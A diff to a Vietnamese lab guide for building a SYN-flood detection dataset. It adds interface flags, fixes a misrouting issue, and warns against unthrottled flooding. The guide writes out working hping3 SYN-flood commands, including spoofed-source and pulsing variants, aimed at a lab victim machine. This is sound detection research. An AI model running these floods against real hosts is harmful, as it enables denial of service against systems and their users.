@@ -106,15 +106,30 @@ tương tự rồi tạo **lưu lượng hợp lệ** (mục 4), **không** ch�
 > Gợi ý: luôn ghi cùng một `--out` để mọi phiên dồn vào một file dataset.
 >
 > **Cách dễ hơn — dẫn từng bước cả lượt:** trên VICTIM chạy
-> `cd /opt/larp-agent && venv/bin/python synflood_run.py --run run_1_train --victim-ip $VICTIM --port $PORT`.
+> `cd /opt/larp-agent && venv/bin/python synflood_run.py --run run_1_train --victim-ip $VICTIM --port $PORT --attacker-iface ens36`.
 > Nó in sẵn lệnh hping3/ab cho từng kịch bản (đúng `$VICTIM`/`$PORT`), chờ bạn Enter,
 > đếm ngược, và cho làm lại riêng từng kịch bản.
+>
+> ⚠️ **Bắt buộc ép giao diện hping3.** Khi máy tấn công có nhiều IP/giao diện (ens33,
+> ens36, tailscale…), hping3 **tự chọn nhầm `lo`** nên gói SYN không rời máy → victim
+> thấy `syn_recv=0` dù bạn đã bắn (nhìn dòng `HPING … (lo …)` là biết). Luôn thêm
+> `-I ens36` vào lệnh hping3 (hoặc truyền `--attacker-iface ens36` cho `synflood_run.py`
+> để nó tự chèn). Đúng thì dòng hping3 in `HPING … (ens36 …)`.
+>
+> ⚠️ **Không dùng `hping3 --flood`.** Tốc độ tối đa (hàng trăm nghìn gói/giây) có thể
+> làm **treo** victim yếu (Metasploitable, kernel 3.13). Các kịch bản dưới đã giới hạn
+> tốc độ bằng `-i uNNN` — đủ tạo tín hiệu mà không hạ máy.
 
 ---
 
 ## 4. Lệnh tạo lưu lượng (chạy trên ATTACKER)
 
 > hping3 cần quyền root (`sudo`). `timeout <giây>` để tự dừng khớp `--duration`.
+> Đặt thêm biến giao diện nối tới victim (xem cảnh báo mục 3) — mọi lệnh hping3 dùng `-I $IFACE`:
+>
+> ```bash
+> IFACE=ens36     # giao diện máy tấn công ra mạng lab 172.16.212.0/24
+> ```
 
 **Kịch bản lành (nhãn 0):**
 
@@ -134,24 +149,25 @@ ab -n 3000 -c 60 http://$VICTIM:$PORT/
 
 ```bash
 # syn_low_rate: tốc độ thấp, không giả IP
-sudo timeout 30 hping3 -S -p $PORT -i u2500 $VICTIM
+sudo timeout 30 hping3 -I $IFACE -S -p $PORT -i u2500 $VICTIM
 
 # syn_spoofed: giả IP nguồn
-sudo timeout 30 hping3 -S -p $PORT --rand-source -i u660 $VICTIM
+sudo timeout 30 hping3 -I $IFACE -S -p $PORT --rand-source -i u660 $VICTIM
 
 # syn_nospoof: không giả IP (IP nguồn thật của attacker)
-sudo timeout 30 hping3 -S -p $PORT -i u400 $VICTIM
+sudo timeout 30 hping3 -I $IFACE -S -p $PORT -i u400 $VICTIM
 
 # syn_pulsing: ngắt quãng (lặp 4s bắn / 3s nghỉ trong 30s)
-for i in 1 2 3 4; do sudo timeout 4 hping3 -S -p $PORT --rand-source -i u400 $VICTIM; sleep 3; done
+for i in 1 2 3 4; do sudo timeout 4 hping3 -I $IFACE -S -p $PORT --rand-source -i u400 $VICTIM; sleep 3; done
 
 # mixed_attack_benign: tấn công + client hợp lệ song song
-sudo timeout 30 hping3 -S -p $PORT --rand-source -i u450 $VICTIM &
+sudo timeout 30 hping3 -I $IFACE -S -p $PORT --rand-source -i u450 $VICTIM &
 ab -n 3000 -c 40 http://$VICTIM:$PORT/ ; wait
 ```
 
 > Chỉnh `-i uNNN` (micro giây giữa gói) để đổi tốc độ nếu máy lab mạnh/yếu khác nhau.
-> Ghi lại lệnh đã dùng vào `--note` để sau truy vết.
+> **Không** hạ xuống `--flood` — dễ treo victim yếu. Ghi lại lệnh đã dùng vào `--note`
+> để sau truy vết. Kiểm nhanh: dòng hping3 phải in `HPING … (ens36 …)`, **không** phải `(lo …)`.
 
 ---
 
